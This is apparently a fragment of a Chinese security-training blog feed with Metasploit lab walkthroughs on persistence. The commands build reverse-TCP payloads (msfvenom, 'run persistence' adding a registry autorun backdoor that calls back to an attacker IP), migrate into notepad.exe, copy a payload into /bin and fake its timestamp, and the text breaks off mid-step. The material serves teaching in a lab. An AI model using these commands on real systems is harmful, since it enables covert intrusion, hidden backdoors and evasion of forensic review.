+<pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">set</span> <span class="n">payload</span> <span class="n">windows</span><span class="o">/</span><span class="n">x64</span><span class="o">/</span><span class="n">meterpreter</span><span class="o">/</span><span class="n">reverse_tcp</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-7bde34af5ea4.webp">
+        <img src="/images/security/sec-7bde34af5ea4.webp"
+             alt="Metasploit 权限维持：（2）生成windows木马 配图 8"
+             
+             loading="lazy" decoding="async" width="1086" height="58"/>
+    </a>
+</div>
+</p>
+<p>再次使用options命令，查看是否已设置正确，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-664c2d9c2cc3.webp">
+        <img src="/images/security/sec-664c2d9c2cc3.webp"
+             alt="Metasploit 权限维持：（2）生成windows木马 配图 9"
+             
+             loading="lazy" decoding="async" width="1378" height="622"/>
+    </a>
+</div>
+</p>
+<p>在上图【Required】列中的LHOST表示为必填项，输入以下命令并按回车，使用set命令设置本机监听IP，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">set LHOST 67.220.91.30
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-48f0ebd7a918.webp">
+        <img src="/images/security/sec-48f0ebd7a918.webp"
+             alt="Metasploit 权限维持：（2）生成windows木马 配图 10"
+             
+             loading="lazy" decoding="async" width="745" height="58"/>
+    </a>
+</div>
+</p>
+<p>再次使用options命令，查看是否已设置正确，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-89d1564d7c63.webp">
+        <img src="/images/security/sec-89d1564d7c63.webp"
+             alt="Metasploit 权限维持：（2）生成windows木马 配图 11"
+             
+             loading="lazy" decoding="async" width="1408" height="627"/>
+    </a>
+</div>
+</p>
+<p>输入<code>run</code>命令并按回车，开启监听并在后台运行，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-b209d0c6eb1a.webp">
+        <img src="/images/security/sec-b209d0c6eb1a.webp"
+             alt="Metasploit 权限维持：（2）生成windows木马 配图 12"
+             
+             loading="lazy" decoding="async" width="741" height="133"/>
+    </a>
+</div>
+</p>
+<h4 id="3进入目标网站的远程桌面并执行shell文件">（3）进入目标网站的远程桌面并执行shell文件</h4><p>右键桌面，弹出的菜单栏中选择【Open Terminal Here】，打开操作机终端，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6beac2af503f.webp">
+        <img src="/images/security/sec-6beac2af503f.webp"
+             alt="Metasploit 权限维持：（3）进入目标网站的远程桌面并执行shell文件 配图 13"
+             
+             loading="lazy" decoding="async" width="326" height="584"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，使用rdesktop命令远程目标服务器，并开启Kali Linux本机的共享目录，共享目录在root用户的桌面，最后使用800x600的分辨率，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">rdesktop -u hacker -p Admin@123. 202.1.10.34 -r disk:h=/root/Desktop -g 800x600
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-25d0abe65df2.webp">
+        <img src="/images/security/sec-25d0abe65df2.webp"
+             alt="Metasploit 权限维持：（3）进入目标网站的远程桌面并执行shell文件 配图 14"
+             
+             loading="lazy" decoding="async" width="1191" height="106"/>
+    </a>
+</div>
+</p>
+<blockquote>
+<p>注：由第六单元的子任务利用系统配置错误进行提权对其添加用户，用户名为【hacker】，密码为【Admin@123.】。</p>
+</blockquote>
+<p>当显示【Do you trust this certificate （yes/no）?】，输入yes并按回车，弹出目标服务器的远程桌面窗口，等待用户相关配置，至到进入桌面，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-a6c3c5df7ea9.webp">
+        <img src="/images/security/sec-a6c3c5df7ea9.webp"
+             alt="Metasploit 权限维持：（3）进入目标网站的远程桌面并执行shell文件 配图 15"
+             
+             loading="lazy" decoding="async" width="1086" height="258"/>
+    </a>
+</div>
+</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-67f7bc398fee.webp">
+        <img src="/images/security/sec-67f7bc398fee.webp"
+             alt="Metasploit 权限维持：（3）进入目标网站的远程桌面并执行shell文件 配图 16"
+             
+             loading="lazy" decoding="async" width="1374" height="1072"/>
+    </a>
+</div>
+</p>
+<p>关闭该窗口，再次输入以下命令并按回车，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">rdesktop -u hacker -p Admin@123. 202.1.10.34 -r disk:h=/root/Desktop -g 800x600
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-14209f567e44.webp">
+        <img src="/images/security/sec-14209f567e44.webp"
+             alt="Metasploit 权限维持：（3）进入目标网站的远程桌面并执行shell文件 配图 17"
+             
+             loading="lazy" decoding="async" width="1159" height="90"/>
+    </a>
+</div>
+</p>
+<blockquote>
+<p>注：此步骤重新刷新kali linux 共享到目标主机的连接。</p>
+</blockquote>
+<p>弹出窗口后，单击任务栏的【文件夹】图标，并单击左侧的【计算机】链接，可看到在其他下方显示【kali上的h系统文件夹】，即表明远程成功同时开启Kali Linux本机的共享目录，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-3fef8acb4895.webp">
+        <img src="/images/security/sec-3fef8acb4895.webp"
+             alt="Metasploit 权限维持：（3）进入目标网站的远程桌面并执行shell文件 配图 18"
+             
+             loading="lazy" decoding="async" width="1383" height="1080"/>
+    </a>
+</div>
+</p>
+<p>双击【kali上的h系统文件夹】，进入Kali Linux本机的共享目录，并复制【shell.exe】至桌面，双击【shell.exe】，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-048402e09bfd.webp">
+        <img src="/images/security/sec-048402e09bfd.webp"
+             alt="Metasploit 权限维持：（3）进入目标网站的远程桌面并执行shell文件 配图 19"
+             
+             loading="lazy" decoding="async" width="1240" height="588"/>
+    </a>
+</div>
+</p>
+<p>回到Metasploit控制台界面，成功返回了一个session会话并进入meterpreter模块，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-1dabc9ca4af0.webp">
+        <img src="/images/security/sec-1dabc9ca4af0.webp"
+             alt="Metasploit 权限维持：（3）进入目标网站的远程桌面并执行shell文件 配图 20"
+             
+             loading="lazy" decoding="async" width="1431" height="169"/>
+    </a>
+</div>
+</p>
+<h3 id="2meterpreter模块添加自启项后门">2.meterpreter模块添加自启项后门</h3><p>输入以下命令并回车，使用run命令执行persistence设置启动项进行权限维持，以5秒一次向攻击机1-kali Linux发送反向TCP连接请求，同时生成vbs的payload后门文件，放置在<code>C:\Users\hacker\AppData\Local\Temp</code>缓存目录下，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">run persistence -P windows/x64/meterpreter/reverse_tcp -X -i 5 -p 4444 -r 67.220.91.30
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-0932e325378c.webp">
+        <img src="/images/security/sec-0932e325378c.webp"
+             alt="Metasploit 权限维持：2.meterpreter模块添加自启项后门 配图 21"
+             
+             loading="lazy" decoding="async" width="1440" height="320"/>
+    </a>
+</div>
+</p>
+<blockquote>
+<p>注：以下persistence模块参数详解：
+-P=指定payload如：windows/x64/meterpreter/reverse_tcp ；
+-X=指定设置后门开机自启动，注册表默认路径为（HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run）
+-i=指定每次连接尝试之间的时间间隔（秒）
+-r=执行需反向连接的IP，即攻击机1-kali Linux</p>
+</blockquote>
+<p>使用exit命令，退出进程，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-c23ff676d339.webp">
+        <img src="/images/security/sec-c23ff676d339.webp"
+             alt="Metasploit 权限维持：2.meterpreter模块添加自启项后门 配图 22"
+             
+             loading="lazy" decoding="async" width="988" height="115"/>
+    </a>
+</div>
+</p>
+<p>使用run命令继续开启监听，等待几秒后自动返回新的session会话，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-a0af4f06d12b.webp">
+        <img src="/images/security/sec-a0af4f06d12b.webp"
+             alt="Metasploit 权限维持：2.meterpreter模块添加自启项后门 配图 23"
+             
+             loading="lazy" decoding="async" width="1440" height="758"/>
+    </a>
+</div>
+</p>
+<blockquote>
+<p>注：在远程窗口中若出现，弹窗可单击【关闭程序】选项，等待几分钟即返回session会话，如下图所示。</p>
+</blockquote>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-e814fec9b345.webp">
+        <img src="/images/security/sec-e814fec9b345.webp"
+             alt="Metasploit 权限维持：2.meterpreter模块添加自启项后门 配图 24"
+             
+             loading="lazy" decoding="async" width="796" height="355"/>
+    </a>
+</div>
+</p>
+<h3 id="3meterpreter模块进程注入迁移">3.meterpreter模块进程注入迁移</h3><p>使用【getpid】命令查看当前进程的PID值为3012（以实际显示的pid值为准），如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-9eaeac566d70.webp">
+        <img src="/images/security/sec-9eaeac566d70.webp"
+             alt="Metasploit 权限维持：3.meterpreter模块进程注入迁移 配图 25"
+             
+             loading="lazy" decoding="async" width="345" height="94"/>
+    </a>
+</div>
+</p>
+<p>使用ps命令，查看目标服务器的进程列表，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-d4fa43439993.webp">
+        <img src="/images/security/sec-d4fa43439993.webp"
+             alt="Metasploit 权限维持：3.meterpreter模块进程注入迁移 配图 26"
+             
+             loading="lazy" decoding="async" width="1344" height="889"/>
+    </a>
+</div>
+</p>
+<p>同时在usr列中显示【WIN-2008\hacker】，显示进程为程序名为【CRPfAHeEaujqUa.exe】PID值为3012，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-953e8f20e716.webp">
+        <img src="/images/security/sec-953e8f20e716.webp"
+             alt="Metasploit 权限维持：3.meterpreter模块进程注入迁移 配图 27"
+             
+             loading="lazy" decoding="async" width="1440" height="279"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，使用run命令执行/post/windows/manage/migreate模块，自动可进行生成新的进程进行注入迁移，由【CRPfAHeEaujqUa.exe】PID值为3012，迁移新的进程PID值为2792，【CRPfAHeEaujqUa.exe】放置在<code>C:\Users\hacker\AppData\Local\Temp</code>缓存目录下，如下所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">run post/windows/manage/migrate
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-608c911e67d9.webp">
+        <img src="/images/security/sec-608c911e67d9.webp"
+             alt="Metasploit 权限维持：3.meterpreter模块进程注入迁移 配图 28"
+             
+             loading="lazy" decoding="async" width="751" height="232"/>
+    </a>
+</div>
+</p>
+<p>使用getuid命令查看进程注入迁移后的PID值为2792，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-08169e0a1e9c.webp">
+        <img src="/images/security/sec-08169e0a1e9c.webp"
+             alt="Metasploit 权限维持：3.meterpreter模块进程注入迁移 配图 29"
+             
+             loading="lazy" decoding="async" width="351" height="58"/>
+    </a>
+</div>
+</p>
+<p>再次使用ps命令，找到对应的PID值2792，发现生成新的进程notepad.exe，即记事本程序，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6bb01834550a.webp">
+        <img src="/images/security/sec-6bb01834550a.webp"
+             alt="Metasploit 权限维持：3.meterpreter模块进程注入迁移 配图 30"
+             
+             loading="lazy" decoding="async" width="1440" height="379"/>
+    </a>
+</div>
+</p>
+<h2 id="实验结论">【实验结论】</h2><p>通过上述操作，使用meterpreter模块加入后门和进程迁移，了解并掌握meterpreter如何使用，符合实验预期。</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>Linux 权限维持</title>
+      <link>https://yuexuan521.github.io/zh/posts/linux-%E6%9D%83%E9%99%90%E7%BB%B4%E6%8C%81/</link>
+      <pubDate>Mon, 18 May 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/linux-%E6%9D%83%E9%99%90%E7%BB%B4%E6%8C%81/</guid>
+      <description>通过使用Metasploit生成反向Tcp连接的Linux可执行文件，分别对该文件进行伪造时间戳、隐藏文件、锁定文件和计划任务添加，同时添加root用户免密钥登录，了解并掌握Linux权限维持技术。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>通过使用Metasplolit生成反向Tcp连接的Linux可执行文件，分别对该文件进行伪造时间戳、隐藏文件、锁定文件和计划任务添加，同时添加root用户免密钥登录，了解并掌握Linux权限维持技术。</p>
+<h2 id="知识点">【知识点】</h2><p>Linux权限维持</p>
+<h2 id="实验原理">【实验原理】</h2><p>Linux权限维持是指在Linux系统中，如何保持和管理文件和目录的权限设置，以确保系统的安全性和稳定性。在Linux中，每个文件和目录都有一组权限，用于控制对其的访问和操作。这些权限包括读取（r）、写入（w）和执行（x）权限，分别表示对文件或目录的读取、写入和执行操作的权限。</p>
+<p>touch指令是在Linux/Unix系统中经常使用的命令，它的主要功能是用来更新访问时间和修改时间，或者创建一个新的空文件。当一个文件不存在时，它将会创建一个新文件。如果文件已经存在，touch命令将会更新文件的时间戳。除此之外，touch指令还可以修改文件的访问和修改时间，让它们匹配其他文件的访问和修改时间。</p>
+<p>chattr命令来自于英文词组“chang attribute”的缩写，其功能是用于更改文件隐藏属性。常用的ls命令仅能能够查看到文件的一般权限、特殊权限、SELinux安全上下文与是否有FACL访问控制列表的情况，且无法查看到文件隐藏属性。</p>
+<p>cron的配置文件位于/etc/crontab和/etc/cron.d/目录下，以及用户个人的crontab文件。每个用户可以使用crontab -e命令编辑个人的任务计划。</p>
+<p>cron使用称为cron表达式的特定格式来指定任务执行时间。一个标准的cron表达式有5个字段，分别表示分钟、小时、日期、月份和星期。</p>
+<p>ssh无密码登录要使用公钥与私钥。linux下可以用ssh-keygen生成公钥/私钥，即利用密钥认证登录。</p>
+<h2 id="软件工具">【软件工具】</h2><ul>
+<li>服务器：Centos 7 1台；防火墙 1台；Kali Linux 1台；</li>
+<li>交换机/路由：交换机 2台；路由器 1台；</li>
+<li>软件：Metasploit。</li>
+</ul>
+<h2 id="实验拓扑">【实验拓扑】</h2><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-a708a900fd2a.webp">
+        <img src="/images/security/sec-a708a900fd2a.webp"
+             alt="Linux 权限维持：【实验拓扑】 配图 1"
+             
+             loading="eager" decoding="async" fetchpriority="high" width="1052" height="712"/>
+    </a>
+</div>
+</p>
+<h2 id="实验预期">【实验预期】</h2><p>1.生成Metasploit反向TCP连接的Linux可执行文件
+2.修改shell文件的时间戳
+3.隐藏文件和锁定文件
+4.添加计划任务
+5.添加root用户免密钥登录</p>
+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1生成metasploit反向tcp连接的linux可执行文件">1.生成Metasploit反向TCP连接的Linux可执行文件</h3><h4 id="1登录攻击机1-kali-linux">（1）登录攻击机1-kali Linux</h4><p>单击上方菜单栏中的【环境申请】按钮启动实验拓扑，选择拓扑图中左上方的【攻击机1-kali Linux】，按右键，在弹出的菜单中选择【控制台】，登录【攻击机1-kali Linux】界面，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-a708a900fd2a.webp">
+        <img src="/images/security/sec-a708a900fd2a.webp"
+             alt="Linux 权限维持：（1）登录攻击机1-kali Linux 配图 2"
+             
+             loading="lazy" decoding="async" width="1052" height="712"/>
+    </a>
+</div>
+</p>
+<h4 id="2生成metasploit反向tcp连接的linux可执行文件">（2）生成Metasploit反向TCP连接的Linux可执行文件</h4><p>登录攻击机1-kali Linux界面，右键桌面，弹出的菜单栏中选择【Open Terminal Here】，打开攻击机1-kali Linux终端，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6beac2af503f.webp">
+        <img src="/images/security/sec-6beac2af503f.webp"
+             alt="Linux 权限维持：（2）生成Metasploit反向TCP连接的Linux可执行文件 配图 3"
+             
+             loading="lazy" decoding="async" width="326" height="584"/>
+    </a>
+</div>
+</p>
+<p>在攻击机1-kali Linux终端中以下命令并按下回车，在桌面生成Windows反向连接Shell木马，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=67.220.91.30 LPORT=4444 -f elf -a x64 &gt;shell
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-9e2bfdb26d51.webp">
+        <img src="/images/security/sec-9e2bfdb26d51.webp"
+             alt="Linux 权限维持：（2）生成Metasploit反向TCP连接的Linux可执行文件 配图 4"
+             
+             loading="lazy" decoding="async" width="1440" height="276"/>
+    </a>
+</div>
+</p>
+<blockquote>
+<p>注：以下为msfvenom命令参数详解：
+-p ：指定使用的payload为linux 64位的反向TCP连接。
+LHOST： 指定本机监听IP。
+LPORT ：指定本机监听端口。
+-a :指定为64位的程序
+-f 指定为elf，并生成名为shell。</p>
+</blockquote>
+<p>输入<code>msfconsole</code>命令并按下回车键，进入Metasploit控制台界面，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-e1643a51a96a.webp">
+        <img src="/images/security/sec-e1643a51a96a.webp"
+             alt="Linux 权限维持：（2）生成Metasploit反向TCP连接的Linux可执行文件 配图 5"
+             
+             loading="lazy" decoding="async" width="1168" height="1033"/>
+    </a>
+</div>
+</p>
+<p>用use参数选择指定模块，输入以下命令选择指定监听模块并按下回车，进入该模块如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">use exploit/multi/handler
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-152758edc426.webp">
+        <img src="/images/security/sec-152758edc426.webp"
+             alt="Linux 权限维持：（2）生成Metasploit反向TCP连接的Linux可执行文件 配图 6"
+             
+             loading="lazy" decoding="async" width="771" height="109"/>
+    </a>
+</div>
+</p>
+<p>使用【option】或【show option】命令显示需填写的参数选项，本实验以【option】命令为例子输入命令并按下回车，本模块默认使用的payload为【generic/shell_reverse_tcp】，而本实验使用payload的是<code>linux/x64/meterpreter/reverse_tcp</code>，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-f3f843a525f2.webp">
+        <img src="/images/security/sec-f3f843a525f2.webp"
+             alt="Linux 权限维持：（2）生成Metasploit反向TCP连接的Linux可执行文件 配图 7"
+             
+             loading="lazy" decoding="async" width="1248" height="610"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，使用set命令，更改payload为linux/x64/meterpreter/reverse_tcp，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">set</span> <span class="n">payload</span> <span class="n">linux</span><span class="o">/</span><span class="n">x64</span><span class="o">/</span><span class="n">meterpreter</span><span class="o">/</span><span class="n">reverse_tcp</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并按回车，使用set命令设置本机监听IP，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">set LHOST 67.220.91.30
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-968f027d424a.webp">
+        <img src="/images/security/sec-968f027d424a.webp"
+             alt="Linux 权限维持：（2）生成Metasploit反向TCP连接的Linux可执行文件 配图 8"
+             
+             loading="lazy" decoding="async" width="1072" height="117"/>
+    </a>
+</div>
+</p>
+<p>使用options命令，查看是否已设置正确，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-aa8f352a0407.webp">
+        <img src="/images/security/sec-aa8f352a0407.webp"
+             alt="Linux 权限维持：（2）生成Metasploit反向TCP连接的Linux可执行文件 配图 9"
+             
+             loading="lazy" decoding="async" width="1251" height="594"/>
+    </a>
+</div>
+</p>
+<p>输入run命令并按回车，开启监听，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-3895cbac36c9.webp">
+        <img src="/images/security/sec-3895cbac36c9.webp"
+             alt="Linux 权限维持：（2）生成Metasploit反向TCP连接的Linux可执行文件 配图 10"
+             
+             loading="lazy" decoding="async" width="769" height="132"/>
+    </a>
+</div>
+</p>
+<h4 id="3上传shell文件">（3）上传shell文件</h4><p>再次右键桌面，弹出的菜单栏中选择【Open Terminal Here】，打开攻击机1-kali Linux终端，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6beac2af503f.webp">
+        <img src="/images/security/sec-6beac2af503f.webp"
+             alt="Linux 权限维持：（3）上传shell文件 配图 11"
+             
+             loading="lazy" decoding="async" width="326" height="584"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，使用scp命令由test用户上传桌面的shell文件至使用202.1.10.57的/bin目录，同时使用如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">scp shell test@202.1.10.57:/bin
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-fdde23eb7180.webp">
+        <img src="/images/security/sec-fdde23eb7180.webp"
+             alt="Linux 权限维持：（3）上传shell文件 配图 12"
+             
+             loading="lazy" decoding="async" width="607" height="135"/>
+    </a>
+</div>
+</p>
+<blockquote>
+<p>注：由第六单元的6.2子任务，利用SUID方式提权添加test用户为root权限，密码为Com.1234。</p>
+</blockquote>
+<p>输入以下命令并按下回车，远程连接目标服务器的SSH，202.1.10.57服务器ssh用户名为【test】，密码为【Com.1234】。如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">ssh test@202.1.10.57
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-69535ea91def.webp">
+        <img src="/images/security/sec-69535ea91def.webp"
+             alt="Linux 权限维持：（3）上传shell文件 配图 13"
+             
+             loading="lazy" decoding="async" width="534" height="166"/>
+    </a>
+</div>
+</p>
+<h3 id="2修改shell文件的时间戳">2.修改shell文件的时间戳</h3><p>登录后，使用cd命令进入/bin目录，输入以下命令并按回车，查看/bin目录内的文件时间戳，可看到a2p文件的时间戳为2017年，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">ls -al .
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-91c55e58107a.webp">
+        <img src="/images/security/sec-91c55e58107a.webp"
+             alt="Linux 权限维持：2.修改shell文件的时间戳 配图 14"
+             
+             loading="lazy" decoding="async" width="1123" height="520"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，查看/bin目录内的shell文件时间戳（以实际上传的文件为准），如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">ls -al shell
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-c4c4d283bffd.webp">
+        <img src="/images/security/sec-c4c4d283bffd.webp"
+             alt="Linux 权限维持：2.修改shell文件的时间戳 配图 15"
+             
+             loading="lazy" decoding="async" width="667" height="73"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，使用touch命令将a2p文件的修改时间和访问时间更新到shell文件上，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">touch -r a2p shell
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-aad35b2d8d8a.webp">
+        <img src="/images/security/sec-aad35b2d8d8a.webp"
+             alt="Linux 权限维持：2.修改shell文件的时间戳 配图 16"
+             
+             loading="lazy" decoding="async" width="595" height="40"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，查看/bin目录内的shell文件时间戳已更新至2017年，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">ls -al shell
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-578b15274f43.webp">
+        <img src="/images/security/sec-578b15274f43.webp"
+             alt="Linux 权限维持：2.修改shell文件的时间戳 配图 17"
+             
+             loading="lazy" decoding="async" width="664" height="66"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，使用chmod命令赋予shell文件可执行权限，查看/bin目录内的shell，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">chmod +x shell
+</span></span><span class="line"><span class="cl">ls -al shell
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-edbbdeb85179.webp">
+        <img src="/images/security/sec-edbbdeb85179.webp"
+             alt="Linux 权限维持：2.修改shell文件的时间戳 配图 18"
+             
+             loading="lazy" decoding="async" width="643" height="97"/>
+    </a>
+</div>
+</p>
+<h3 id="3隐藏文件和锁定文件">3.隐藏文件和锁定文件</h3><p>输入以下命令并按回车，使用ls命令可查看到shell文件，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">ls|grep shell
